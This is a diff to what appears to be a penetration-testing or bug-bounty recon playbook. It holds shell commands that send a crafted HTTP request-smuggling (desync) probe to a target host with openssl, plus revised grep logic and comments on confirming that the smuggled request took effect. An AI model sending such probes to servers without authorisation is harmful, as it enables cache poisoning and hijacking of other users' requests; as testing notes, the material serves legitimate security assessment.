@@ -50,7 +50,9 @@ GET /poison HTTP/1.1
 T=target.tld; O="$HOME/recon/$T"; D="$O/desync"; mkdir -p "$D"
 printf 'POST / HTTP/1.1\r\nHost: %s\r\nContent-Length: 0\r\n\r\nGET /canary HTTP/1.1\r\nHost: %s\r\n\r\n' "$T" "$T" \
   | openssl s_client -connect "$T:443" -servername "$T" -quiet > "$D/raw.txt" 2>/dev/null
-grep -E 'HTTP/1|canary' "$D/raw.txt"
+# A real desync shows request 2 answered with the injected prefix or redirect, not just two request lines.
+grep -E 'HTTP/1.1 30[0-9]|Location:|canary' "$D/raw.txt"
+# Use a connection-reusing client (browser or a socket that sends both requests), not one-shot openssl.
 ```
 
 ## GATES
